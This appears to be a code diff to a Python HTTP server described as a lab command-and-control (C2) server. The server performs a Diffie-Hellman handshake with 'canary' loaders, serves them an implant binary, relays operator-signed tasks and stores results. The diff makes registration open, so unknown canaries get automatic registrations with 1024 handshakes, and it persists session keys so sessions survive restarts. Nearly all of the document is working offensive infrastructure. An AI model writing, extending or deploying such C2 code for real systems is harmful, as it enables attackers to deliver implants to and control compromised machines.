@@ -5,22 +5,25 @@ Payloads hit  http://$C2_HOST:$C2_PORT/<anything>  (any method, any path).
 Lab C2, protocol v2 (enabled when <c2dir>/v2/conf.json and <c2dir>/v2/dh.json exist).
 Every request is still logged first, and every request that is not a *valid* C2 message gets the very same
 answer as any other path: 200, text/plain, "ok\\n". Only two things get a different answer:
-  * a valid handshake (POST <path>, body 0x01 | A | sealed hello) from a gate-matching canary that is REGISTERED
-    (reg/<canary>.json, created by `c2ctl.py register`), whose registration has not expired and has not been used
-    yet (one session per registration: first handshake wins, every later one is refused and raises an alert);
+  * a valid handshake (POST <path>, body 0x01 | A | sealed hello) from a gate-matching canary. Registration is
+    open: an unknown canary is registered automatically on first use (fresh K_c, OPEN_MAX handshakes, rolling
+    expiry; reg/<canary>.json with "auto": true). A registration created by `c2ctl.py register` keeps its strict
+    rules instead (own ttl, default one handshake: first handshake wins, later ones are refused and alert);
   * a valid session message (POST <path>, body 0x02 | sid | sealed msg) for a live session, with a fresh sequence
     number.
 Key exchange: RFC 3526 MODP-2048. A = g^x (loader, fresh), S = g^s (server static, dh.json, never leaves the VPS),
 B = g^y (server, fresh per session, discarded). Hello sealed under H("h0"|g^xs|A); reply and implant sealed under
 k1 = H("h1"|g^xs|g^xy|A|B); m = HMAC(K_c, "sess"|A|B|canary) where K_c is the per-canary random value created
 at registration on this host only; session key K = H("k"|k1|m|canary), sid = H("sid"|A|B|m)[:16].
-Session keys live in this process only (a restart drops live sessions). The server never signs anything: the
+Session keys are persisted per session (sessions/<sid>.state.json, 0600, inside the 0700 state dir - the same
+protection level as the RSA signing key) and restored on start: a server restart keeps live sessions, and the
+persisted sequence counters keep replay protection intact across restarts. The server never signs anything: the
 implant (implant.bin) is pinned by SHA-256 in the loader, every task (queue/<sid>/<id>.json) arrives pre-signed
 by the operator's RSA key.
 State under <c2dir>/v2: conf.json dh.json implant.bin reg/ sessions/ queue/<sid>/ delivered/<sid>/
 results/<canary>/<sid>/ timeline.jsonl alerts.jsonl hsA.txt.
 usage: callback.py [log] [port] [c2dir]"""
-import base64, hashlib, hmac, json, os, re, sys, threading, time, urllib.parse
+import base64, hashlib, hmac, json, os, re, secrets, sys, threading, time, urllib.parse
 from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
 
 LOG = sys.argv[1] if len(sys.argv) > 1 else "/state/callbacks.jsonl"
@@ -46,6 +49,8 @@ try:
 except Exception:
     PATH = GATE = DHS = None
     LIFE = 0
+OPEN_TTL = 12 * 3600      # lifetime of an auto (never registered) canary's registration, renewed on use
+OPEN_MAX = 1024           # handshake budget of an auto registration; a `c2ctl register` one defaults to 1
 LOCK = threading.Lock()
 SESS = {}
 try:
@@ -53,6 +58,44 @@ try:
         SEENA = set(_f.read().split())
 except OSError:
     SEENA = set()
+
+
+def _save_state(sid, s):
+    """persist one session's secrets + counters so a server restart can restore it (the implant holds K and
+    re-derives the same keys; the server only needs kc/ks/q back). 0600, in the 0700 state dir - the same
+    protection level as the RSA signing key."""
+    p = os.path.join(V2, "sessions", sid.hex() + ".state.json")
+    _wjson(p, {"sid": sid.hex(), "canary": s["canary"], "kc": s["kc"].hex(), "ks": s["ks"].hex(), "q": s["q"],
+               "end": s["end"], "polls": s["polls"], "last_poll": s.get("last_poll", 0)})
+    try:
+        os.chmod(p, 0o600)
+    except OSError:
+        pass
+
+
+def _load_sessions():
+    """restore sessions that have not expired yet; entries without a state file (old or foreign) are ignored"""
+    now = time.time()
+    try:
+        names = sorted(os.listdir(os.path.join(V2, "sessions")))
+    except OSError:
+        return
+    for n in names:
+        if not n.endswith(".state.json"):
+            continue
+        try:
+            with open(os.path.join(V2, "sessions", n)) as f:
+                s = json.load(f)
+            sid = bytes.fromhex(s["sid"])
+            assert len(sid) == 16 and s["end"] > now
+            SESS[sid] = {"canary": s["canary"], "kc": bytes.fromhex(s["kc"]), "ks": bytes.fromhex(s["ks"]),
+                         "q": int(s.get("q", 0)), "end": s["end"], "polls": int(s.get("polls", 0)),
+                         "last_poll": s.get("last_poll", 0)}
+        except Exception:
+            continue
+
+
+_load_sessions()
 
 
 # ------------------------------------------------------------------ helpers
@@ -113,6 +156,33 @@ def _short(s, n=300):
     return s[:n]
 
 
+def _reg(can, now, info):
+    """Registration for a gate-matching canary, or None to refuse. Open registration: a canary nobody registered
+    gets one automatically on first use (fresh K_c, OPEN_MAX handshakes, rolling OPEN_TTL expiry, "auto": true);
+    an expired auto one is renewed. A `c2ctl register` registration keeps its strict rules: expired -> refused,
+    and its handshake budget (default 1) exhausted -> second-handshake refusal."""
+    rp = os.path.join(V2, "reg", can + ".json")
+    try:
+        with open(rp) as f:
+            reg = json.load(f)
+    except Exception:
+        reg = None
+    if not isinstance(reg, dict):
+        reg = None
+    if reg is None or (reg.get("auto") and now >= reg.get("na", 0)):
+        reg = {"canary": can, "kc": secrets.token_hex(32), "created": round(now, 3), "na": round(now + OPEN_TTL, 3),
+               "max": OPEN_MAX, "used": 0, "sids": [], "auto": True}
+        _wjson(rp, reg)
+        ev("auto_registered", canary=can, na=reg["na"], max=OPEN_MAX)
+    elif now >= reg.get("na", 0):
+        ev("hs_refused", why="registration-expired", authed=False, alert=True, **info)
+        return None
+    elif reg.get("used", 0) >= reg.get("max", 1):
+        ev("hs_refused", why="second-handshake", authed=False, alert=True, first_sids=reg.get("sids", []), **info)
+        return None
+    return reg
+
+
 # ------------------------------------------------------------------ handshake
 def handshake(body, src, ua):
     A = body[1:257]
@@ -147,18 +217,8 @@ def handshake(body, src, ua):
         if not GATE.fullmatch(can):
             ev("hs_refused", why="gate", authed=False, alert=True, **info)
             return None
-        rp = os.path.join(V2, "reg", can + ".json")
-        try:
-            with open(rp) as f:
-                reg = json.load(f)
-        except Exception:
-            ev("hs_refused", why="unregistered", authed=False, alert=True, **info)
-            return None
-        if now >= reg.get("na", 0):
-            ev("hs_refused", why="registration-expired", authed=False, alert=True, **info)
-            return None
-        if reg.get("used", 0) >= reg.get("max", 1):
-            ev("hs_refused", why="second-handshake", authed=False, alert=True, first_sids=reg.get("sids", []), **info)
+        reg = _reg(can, now, info)
+        if reg is None:
             return None
         try:
             with open(os.path.join(V2, "implant.bin"), "rb") as f:
@@ -176,11 +236,13 @@ def handshake(body, src, ua):
         sid = H(b"sid" + A + B + m).digest()[:16]
         reg["used"] = reg.get("used", 0) + 1
         reg.setdefault("sids", []).append(sid.hex())
-        _wjson(rp, reg)
+        _wjson(os.path.join(V2, "reg", can + ".json"), reg)
         end = now + LIFE + 60
         SESS[sid] = {"canary": can, "kc": H(K + b"c2s").digest(), "ks": H(K + b"s2c").digest(), "q": 0, "end": end,
-                     "polls": 0}
-        meta = dict(info, sid=sid.hex(), hs_t=round(now, 3), end=round(end, 3), implant_sha256=H(imp).hexdigest())
+                     "polls": 0, "last_poll": now}
+        _save_state(sid, SESS[sid])
+        meta = dict(info, sid=sid.hex(), hs_t=round(now, 3), end=round(end, 3), last_poll=round(now, 3),
+                    implant_sha256=H(imp).hexdigest())
         _wjson(os.path.join(V2, "sessions", sid.hex() + ".json"), meta)
         ev("hs_ok", authed=True, sid=sid.hex(), **info)
         ev("implant_sent", authed=True, sid=sid.hex(), canary=can, bytes=len(imp), sha256=meta["implant_sha256"])
@@ -221,6 +283,10 @@ def session(body, src, ua):
         for k in [k for k, s in SESS.items() if time.time() > s["end"] + 120]:
             ev("session_dropped", sid=k.hex(), canary=SESS[k]["canary"], polls=SESS[k]["polls"])
             del SESS[k]
+            try:
+                os.unlink(os.path.join(V2, "sessions", k.hex() + ".state.json"))
+            except OSError:
+                pass
         s = SESS.get(sid)
     if not s:
         ev("unauth", why="no-session", sid=sid.hex(), src=src, ua=ua, authed=False, blen=len(body))
@@ -241,6 +307,17 @@ def session(body, src, ua):
             ev("unauth", why="replay", sid=sidhex, canary=can, src=src, ua=ua, authed=False, q=q, last_q=s["q"])
             return None
         s["q"] = q
+    # the message is authentic: this is a heartbeat - persist counters + keys (restart-safe) and stamp the meta
+    s["last_poll"] = round(time.time(), 3)
+    try:
+        _save_state(sid, s)
+        mp = os.path.join(V2, "sessions", sidhex + ".json")
+        with open(mp) as f:
+            meta = json.load(f)
+        meta["last_poll"] = s["last_poll"]
+        _wjson(mp, meta)
+    except Exception:
+        pass
     m = j.get("m")
     base = {"authed": True, "sid": sidhex, "canary": can, "src": src, "ua": ua, "q": q}
     if m == "hi":
